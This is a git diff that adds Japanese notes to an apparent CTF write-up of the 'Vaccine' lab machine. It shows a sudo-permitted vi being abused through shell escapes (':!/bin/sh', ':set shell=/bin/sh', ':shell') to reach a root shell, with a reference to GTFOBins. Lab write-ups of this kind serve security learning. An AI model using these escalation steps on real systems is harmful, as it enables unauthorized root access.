@@ -174,3 +174,31 @@ Matching Defaults entries for postgres on vaccine:
 User postgres may run the following commands on vaccine:
     (ALL) /bin/vi /etc/postgresql/11/main/pg_hba.conf
 ```
+
+下記を見たが良く分からず。
+```
+$ sudo vi /etc/postgresql/11/main/pg_hba.conf
+```
+
+公式walkthrouを見ると、
+[viの権限昇格を紹介しているサイト](https://gtfobins.github.io/gtfobins/vi/#sudo)がのっていて、それを実行すると良かった。
+[GTFOBins](https://gtfobins.github.io/)というLinuxコマンドの権限バイパスをする手法がまとまっていた。
+
+sudo経由で昇格をめざすもNG.
+```
+postgres@vaccine:~$ sudo vi -c ':!/bin/sh' /dev/null
+Sorry, user postgres is not allowed to execute '/usr/bin/vi -c :!/bin/sh /dev/null' as root on vaccine.
+```
+
+system shellｗを得たあと、sudo でviを起動して、
+再度シェルを起こすとrootとなる。
+```
+$ vi
+:set shell=/bin/sh
+:shell
+
+$ sudo vi   /etc/postgresql/11/main/pg_hba.conf
+:shell
+
+root@vaccine:/var/lib/postgresql#
+```
